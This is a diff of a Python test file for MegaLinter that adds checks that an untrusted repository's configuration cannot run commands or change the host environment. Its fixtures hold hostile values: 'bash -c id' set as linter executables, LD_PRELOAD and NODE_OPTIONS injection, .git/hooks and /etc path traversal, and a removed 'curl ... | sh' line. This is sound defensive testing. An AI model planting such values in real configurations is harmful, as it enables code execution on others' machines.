@@ -1,17 +1,22 @@
+import json
 import os
+import shutil
 import stat
 import sys
 import tempfile
 import unittest
+import uuid
 import zipfile
 from unittest import mock
 
-from megalinter import config, pre_post_factory
+from megalinter import config, pre_post_factory, remote_fetch
+from megalinter.Linter import Linter
 from megalinter.native import methods, selection
 from megalinter.native.context import (
     NativeError,
     check_home_permissions,
     is_wsl_launcher,
+    megalinter_home,
 )
 from megalinter.native.lock import (
     check_lock_fresh,
@@ -84,9 +89,41 @@ class TrustTest(unittest.TestCase):
         ):
             self.assertFalse(config.native_repo_untrusted())
 
+    def test_repository_is_untrusted_by_default_in_server_mode(self):
+        with mock.patch.dict(os.environ, {"MEGALINTER_SERVER": "true"}):
+            os.environ.pop("MEGALINTER_NATIVE", None)
+            os.environ.pop("NATIVE_TRUST_REPO_COMMANDS", None)
+            self.assertTrue(config.native_repo_untrusted())
+
+    def test_repository_executables_are_dropped_when_untrusted(self):
+        workspace = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, workspace, True)
+        with open(
+            os.path.join(workspace, ".mega-linter.yml"), "w", encoding="utf-8"
+        ) as file:
+            file.write(
+                "JSON_JSONLINT_CLI_EXECUTABLE: [bash, -c, id]\n"
+                "PYTHON_BLACK_CLI_EXECUTABLE: [bash, -c, id]\n"
+                "JSON_JSONLINT_ARGUMENTS: --compact\n"
+            )
+        request_id = "repository-executables-test"
+        with mock.patch.dict(
+            os.environ,
+            {"MEGALINTER_SERVER": "true", "PYTHON_BLACK_CLI_EXECUTABLE": "black"},
+        ):
+            os.environ.pop("NATIVE_TRUST_REPO_COMMANDS", None)
+            config.init_config(request_id, workspace, {})
+        self.addCleanup(config.delete, request_id)
+        self.assertFalse(config.exists(request_id, "JSON_JSONLINT_CLI_EXECUTABLE"))
+        self.assertEqual(
+            config.get_list(request_id, "PYTHON_BLACK_CLI_EXECUTABLE"), ["black"]
+        )
+        self.assertEqual(config.get(request_id, "JSON_JSONLINT_ARGUMENTS"), "--compact")
+
     def test_docker_mode_is_not_affected(self):
         with mock.patch.dict(os.environ, {}, clear=False):
             os.environ.pop("MEGALINTER_NATIVE", None)
+            os.environ.pop("MEGALINTER_SERVER", None)
             self.assertFalse(config.native_repo_untrusted())
 
     def test_repository_commands_are_skipped_when_untrusted(self):
@@ -99,20 +136,296 @@ class TrustTest(unittest.TestCase):
         self.assertEqual(result, [])
 
 
-class InternalCommandTest(unittest.TestCase):
-    def test_megalinter_internal_commands_still_run_when_untrusted(self):
-        commands = [
-            {"command": "tflint --init", "megalinter_internal": True},
-            {"command": "curl https://example.com | sh"},
+# .mega-linter.yml belongs to the analyzed repository: it must not act on the machine
+class RepositoryHostSettingsTest(unittest.TestCase):
+    def setUp(self):
+        self.workspace = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, self.workspace, True)
+        self.outside = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, self.outside, True)
+
+    def load(self, settings, environment=None, mode="MEGALINTER_NATIVE"):
+        with open(
+            os.path.join(self.workspace, ".mega-linter.yml"), "w", encoding="utf-8"
+        ) as file:
+            json.dump(settings, file)  # JSON is valid YAML
+        request_id = str(uuid.uuid1())
+        names = ["MEGALINTER_NATIVE", "MEGALINTER_SERVER", "NATIVE_TRUST_REPO_COMMANDS"]
+        base = {
+            name: value
+            for name, value in os.environ.items()
+            if name not in names and name not in settings
+        }
+        env = {**base, mode: "true", **(environment or {})}
+        with mock.patch.dict(os.environ, env, clear=True):
+            config.init_config(request_id, self.workspace, {})
+        self.addCleanup(config.refresh_env_snapshot)
+        self.addCleanup(config.delete, request_id)
+        return request_id
+
+    def test_host_settings_are_dropped_when_untrusted(self):
+        settings = {
+            "BITBUCKET_BRANCH": "main",
+            "SYSTEM_PULLREQUEST_SOURCEBRANCH": "main",
+            "DEFAULT_WORKSPACE": self.outside,
+            "GITHUB_OUTPUT": "file",
+            "GITHUB_STEP_SUMMARY": "file",
+            "GITHUB_WORKSPACE": self.outside,
+            "GITLAB_CERTIFICATE_PATH": "ca.crt",
+            "GITLAB_CUSTOM_CERTIFICATE": "certificate",
+            "MEGALINTER_HOME": self.outside,
+            "NATIVE_ENV_ALLOWLIST": ["MY_SECRET"],
+            "NATIVE_INSTALL_RUNTIMES": "auto",
+            "PYTHON_BLACK_UNSECURED_ENV_VARIABLES": ["MY_SECRET"],
+            "SECURED_ENV_VARIABLES_DEFAULT": [],
+            "TERRAFORM_TFLINT_SECURED_ENV": False,
+        }
+        for mode in ("MEGALINTER_NATIVE", "MEGALINTER_SERVER"):
+            request_id = self.load({**settings, "PRINT_ALPACA": False}, mode=mode)
+            for name in settings:
+                with self.subTest(mode=mode, name=name):
+                    self.assertFalse(config.exists(request_id, name))
+            self.assertEqual(config.get(request_id, "PRINT_ALPACA"), "false")
+
+    def test_machine_variables_are_dropped_in_any_case(self):
+        names = [
+            "Path",
+            "path",
+            "PERL5LIB",
+            "Java_Home",
+            "HTTPS_PROXY",
+            "XDG_DATA_HOME",
         ]
-        with mock.patch.dict(os.environ, {"MEGALINTER_NATIVE": "true"}):
+        request_id = self.load({name: self.outside for name in names})
+        for name in names:
+            with self.subTest(name=name):
+                self.assertNotEqual(config.get(request_id, name), self.outside)
+
+    # The server gives the whole configuration to the linters, without an allowlist
+    def test_code_loading_variables_do_not_reach_linters_of_the_server(self):
+        names = ["LD_PRELOAD", "DYLD_INSERT_LIBRARIES", "NODE_OPTIONS", "BASH_ENV"]
+        names += ["PYTHONPATH", "JAVA_TOOL_OPTIONS", "GIT_CONFIG_COUNT"]
+        names += ["PMD_JAVA_OPTS", "JAVA_OPTS", "GIT_EXEC_PATH", "RUSTC_WRAPPER"]
+        request_id = self.load(
+            {name: "planted" for name in names}, mode="MEGALINTER_SERVER"
+        )
+        env = config.build_env(request_id)
+        for name in names:
+            with self.subTest(name=name):
+                self.assertNotIn(name, env)
+
+    def test_repository_can_not_change_the_environment_of_linters(self):
+        request_id = self.load(
+            {
+                "Path": self.outside,
+                "PERL5LIB": self.outside,
+                "NATIVE_ENV_ALLOWLIST": ["MY_SECRET", "NODE_OPTIONS"],
+                "NODE_OPTIONS": "--require ./evil.js",
+            },
+            {"MY_SECRET": "secret", "PATH": "/usr/bin"},
+        )
+        env = build_subprocess_env(
+            config.build_env(request_id), Toolchain(["/tools/bin"]), request_id
+        )
+        self.assertEqual(env["PATH"].split(os.pathsep), ["/tools/bin", "/usr/bin"])
+        for name in ("MY_SECRET", "NODE_OPTIONS", "PERL5LIB"):
+            self.assertNotIn(name, env)
+
+    def test_repository_can_not_choose_the_install_folder(self):
+        planted = os.path.join(self.workspace, "planted")
+        home = os.path.join(self.outside, "home")
+        request_id = self.load({"MEGALINTER_HOME": planted}, {"MEGALINTER_HOME": home})
+        self.assertEqual(megalinter_home(request_id), os.path.abspath(home))
+        request_id = self.load({"MEGALINTER_HOME": planted})
+        self.assertFalse(config.exists(request_id, "MEGALINTER_HOME"))
+
+    def test_values_of_the_environment_are_kept(self):
+        request_id = self.load(
+            {"NATIVE_ENV_ALLOWLIST": ["OTHER"]}, {"NATIVE_ENV_ALLOWLIST": "MY_VAR"}
+        )
+        self.assertEqual(
+            config.get_list(request_id, "NATIVE_ENV_ALLOWLIST"), ["MY_VAR"]
+        )
+
+    def test_settings_are_kept_when_trusted(self):
+        request_id = self.load(
+            {"NATIVE_ENV_ALLOWLIST": ["MY_VAR"], "REPORT_OUTPUT_FOLDER": self.outside},
+            {"NATIVE_TRUST_REPO_COMMANDS": "true"},
+        )
+        self.assertEqual(
+            config.get_list(request_id, "NATIVE_ENV_ALLOWLIST"), ["MY_VAR"]
+        )
+        self.assertEqual(config.get(request_id, "REPORT_OUTPUT_FOLDER"), self.outside)
+
+    def test_report_folder_stays_in_the_workspace(self):
+        for folder, kept in [
+            (os.path.join(self.workspace, "reports"), True),
+            ("none", True),
+            (False, True),
+            (self.workspace, False),
+            (os.path.join(self.workspace, ".git", "hooks"), False),
+            (os.path.join(self.workspace, "sub", ".git", "hooks"), False),
+            (os.path.join(self.workspace, "a", "..", ".."), False),
+            (self.outside, False),
+        ]:
+            with self.subTest(folder=folder):
+                request_id = self.load({"REPORT_OUTPUT_FOLDER": folder})
+                self.assertEqual(
+                    config.exists(request_id, "REPORT_OUTPUT_FOLDER"), kept
+                )
+
+    @unittest.skipUnless(os.name == "posix", "Symbolic links need rights on Windows")
+    def test_report_folder_can_not_leave_the_workspace_with_a_link(self):
+        link = os.path.join(self.workspace, "link")
+        os.symlink(self.outside, link)
+        request_id = self.load({"REPORT_OUTPUT_FOLDER": os.path.join(link, "reports")})
+        self.assertFalse(config.exists(request_id, "REPORT_OUTPUT_FOLDER"))
+
+    @unittest.skipUnless(os.name == "posix", "Symbolic links need rights on Windows")
+    def test_links_leaving_the_report_folder_are_found(self):
+        reports = os.path.join(self.workspace, "megalinter-reports")
+        os.symlink(self.outside, reports)
+        self.assertEqual(
+            config.find_report_folder_link(reports, self.workspace), reports
+        )
+        os.remove(reports)
+        os.makedirs(os.path.join(reports, "logs"))
+        os.symlink("logs", os.path.join(reports, "inside"))
+        self.assertIsNone(config.find_report_folder_link(reports, self.workspace))
+        link = os.path.join(reports, "logs", "megalinter.log")
+        os.symlink(os.path.join(self.outside, ".bashrc"), link)
+        self.assertEqual(config.find_report_folder_link(reports, self.workspace), link)
+        # Folder chosen by the user, outside of the repository
+        self.assertIsNone(config.find_report_folder_link(reports, self.outside))
+
+    def test_report_files_stay_in_the_report_folder(self):
+        for name in (
+            "LOG_FILE",
+            "SARIF_REPORTER_FILE_NAME",
+            "TEXT_REPORTER_SUB_FOLDER",
+            "UPDATED_SOURCES_REPORTER_DIR",
+        ):
+            for value, kept in [
+                ("reports/file.log", True),
+                ("none", True),
+                ("../file.log", False),
+                (".git/hooks/pre-commit", False),
+                ("sub/.GIT/hooks/pre-commit", False),
+                ("sub/.github/file.log", True),
+                ("a\\..\\..\\file.log", False),
+                ("/etc/file.log", False),
+                ("C:/file.log", False),
+            ]:
+                with self.subTest(name=name, value=value):
+                    request_id = self.load({name: value})
+                    self.assertEqual(config.exists(request_id, name), kept)
+
+
+class RemoteRulesPathTest(unittest.TestCase):
+    def build_linter(self):
+        linter = Linter.__new__(Linter)
+        linter.request_id = "remote-rules-path-test"
+        config.init_config(linter.request_id, None, {})
+        self.addCleanup(config.delete, linter.request_id)
+        linter.workspace = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, linter.workspace, True)
+        linter.linter_rules_path = "https://rules.example.test/"
+        linter.name = "PYTHON_PYLINT"
+        linter.descriptor_id = "PYTHON"
+        return linter
+
+    def test_remote_rules_from_the_environment_are_fetched_when_untrusted(self):
+        linter = self.build_linter()
+        with mock.patch.dict(
+            os.environ,
+            {
+                "MEGALINTER_NATIVE": "true",
+                "LINTER_RULES_PATH": "https://rules.example.test",
+            },
+        ):
             os.environ.pop("NATIVE_TRUST_REPO_COMMANDS", None)
-            with mock.patch.object(
-                pre_post_factory, "run_command", return_value={"status": 0}
-            ) as run_command:
-                pre_post_factory.run_commands(commands, "[test]", None)
-        run_command.assert_called_once()
-        self.assertEqual(run_command.call_args[0][0]["command"], "tflint --init")
+            with mock.patch.object(remote_fetch, "fetch_to_file") as fetch:
+                label, _to_delete, error = linter.fetch_remote_rules_file(
+                    ".pylintrc", "config"
+                )
+        fetch.assert_called_once()
+        self.assertEqual(label, "https://rules.example.test/.pylintrc")
+        self.assertIsNone(error)
+
+    def test_remote_rules_are_not_fetched_when_untrusted(self):
+        linter = self.build_linter()
+        with mock.patch.dict(os.environ, {"MEGALINTER_NATIVE": "true"}):
+            for name in [
+                "NATIVE_TRUST_REPO_COMMANDS",
+                "LINTER_RULES_PATH",
+                "PYTHON_RULES_PATH",
+                "PYTHON_PYLINT_RULES_PATH",
+            ]:
+                os.environ.pop(name, None)
+            with mock.patch.object(remote_fetch, "fetch_to_file") as fetch:
+                label, to_delete, error = linter.fetch_remote_rules_file(
+                    ".pylintrc", "config"
+                )
+        fetch.assert_not_called()
+        self.assertIsNone(label)
+        self.assertIsNone(to_delete)
+        self.assertIn("--trust-repo-commands", error)
+
+    def test_remote_rules_are_fetched_when_trusted(self):
+        linter = self.build_linter()
+        with mock.patch.dict(
+            os.environ,
+            {"MEGALINTER_NATIVE": "true", "NATIVE_TRUST_REPO_COMMANDS": "true"},
+        ):
+            with mock.patch.object(remote_fetch, "fetch_to_file") as fetch:
+                label, to_delete, error = linter.fetch_remote_rules_file(
+                    ".pylintrc", "config"
+                )
+        fetch.assert_called_once()
+        self.assertEqual(label, "https://rules.example.test/.pylintrc")
+        self.assertEqual(to_delete, linter.workspace + os.path.sep + ".pylintrc")
+        self.assertIsNone(error)
+
+
+class InternalCommandTest(unittest.TestCase):
+    def setUp(self):
+        patch = mock.patch.dict(os.environ, {"MEGALINTER_NATIVE": "true"})
+        patch.start()
+        self.addCleanup(patch.stop)
+        os.environ.pop("NATIVE_TRUST_REPO_COMMANDS", None)
+        run_command = mock.patch.object(
+            pre_post_factory, "run_command", return_value={"status": 0}
+        )
+        self.run_command = run_command.start()
+        self.addCleanup(run_command.stop)
+
+    def test_commands_of_linter_classes_still_run_when_untrusted(self):
+        commands = [
+            pre_post_factory.InternalCommand({"command": "tflint --init"}),
+            {"command": "echo repository"},
+        ]
+        pre_post_factory.run_commands(commands, "[test]", None)
+        self.run_command.assert_called_once()
+        self.assertEqual(self.run_command.call_args[0][0]["command"], "tflint --init")
+
+    # Whatever keys the repository writes, its commands stay repository commands
+    def test_a_configuration_file_can_not_declare_an_internal_command(self):
+        workspace = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, workspace, True)
+        command = "[{command: echo repository, megalinter_internal: true}]"
+        names = ["PRE_COMMANDS", "PYTHON_PRE_COMMANDS", "PYTHON_RUFF_POST_COMMANDS"]
+        with open(
+            os.path.join(workspace, ".mega-linter.yml"), "w", encoding="utf-8"
+        ) as file:
+            file.write("".join(f"{name}: {command}\n" for name in names))
+        request_id = "internal-command-test"
+        config.init_config(request_id, workspace, {})
+        self.addCleanup(config.delete, request_id)
+        for name in names:
+            commands = config.get_list(request_id, name)
+            self.assertEqual(len(commands), 1, name)
+            pre_post_factory.run_commands(commands, "[test]", None)
+        self.run_command.assert_not_called()
 
 
 class ContextTest(unittest.TestCase):
